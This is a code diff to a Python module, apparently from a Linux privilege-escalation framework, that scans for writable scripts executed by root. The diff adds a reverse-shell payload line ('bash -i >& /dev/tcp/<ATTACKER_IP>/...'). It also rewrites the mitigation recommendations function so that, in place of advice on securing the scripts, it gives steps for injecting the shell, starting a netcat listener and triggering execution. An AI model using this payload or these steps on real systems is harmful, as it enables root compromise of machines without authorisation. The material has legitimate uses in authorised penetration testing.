@@ -8,6 +8,7 @@ class RootScripts(LinuxModule):
     def __init__(self, logger: Logger, executor: Executor, validator: Validator, config: Dict[str, Any], module_name: str, technique_id: int):
         super().__init__(logger, executor, validator, config, module_name, technique_id, 
                         "Find writable scripts executed by root")
+        self.results = {}
         
         self.dirs_to_scan = [
             "/etc/cron.", "/etc/init.d", "/etc/systemd/system",
@@ -52,7 +53,8 @@ class RootScripts(LinuxModule):
             exploitable.append({
                 'script': script,
                 'severity': severity,
-                'reason': reason
+                'reason': reason,
+                'exploit': f"Inject a reverse shell payload into {script} (e.g., 'echo \'bash -i >& /dev/tcp/<ATTACKER_IP>/<ATTACKER_PORT> 0>&1\' >> {script}'). Wait for the script to be executed by root."
             })
             
             # Log finding
@@ -67,11 +69,26 @@ class RootScripts(LinuxModule):
         """
         Provide recommendations for mitigating risks found by this module.
         """
-        if not findings:
+        if not findings or not findings.get('exploitable'):
             return "No specific recommendations. No root-owned writable scripts found."
 
-        recommendations = ["Review the following root-owned writable scripts for potential misuse or privilege escalation:"]
-        for finding in findings.get("root_owned_writable_scripts", []):
-            recommendations.append(f"- {finding}")
-        recommendations.append("Ensure these scripts are not executable by unprivileged users or that their content is secure.")
+        recommendations = ["Writable root-owned scripts found. These can be modified to execute arbitrary commands as root.",
+                           "**Top Recommendation:** Inject a reverse shell payload into one of the writable root scripts and set up a listener.",
+                           "**Steps:**",
+                           "1. **Choose a script:** Select one of the following writable root scripts:"]
+        
+        for finding in findings.get("exploitable", []):
+            recommendations.append(f"   - {finding.get('script')} (Severity: {finding.get('severity')})")
+        
+        recommendations.extend([
+            "2. **Inject payload:** Use a command like the following to add a reverse shell to the chosen script (replace <ATTACKER_IP> and <ATTACKER_PORT>):",
+            "   `echo 'bash -i >& /dev/tcp/<ATTACKER_IP>/<ATTACKER_PORT> 0>&1' >> /path/to/chosen_script`",
+            "   *Note: Ensure the payload is appropriate for the script type (e.g., Python for .py, Bash for .sh).*",
+            "3. **Set up listener:** On your attacking machine, set up a netcat listener:",
+            "   `nc -lvnp <ATTACKER_PORT>`",
+            "4. **Wait for execution:** The reverse shell will connect when the root-owned script is next executed.",
+            "**Next Steps:**",
+            "- If the script is not frequently executed, consider if there's a way to trigger its execution.",
+            "- Explore other writable root scripts for alternative exploitation paths."
+        ])
         return "\n".join(recommendations)
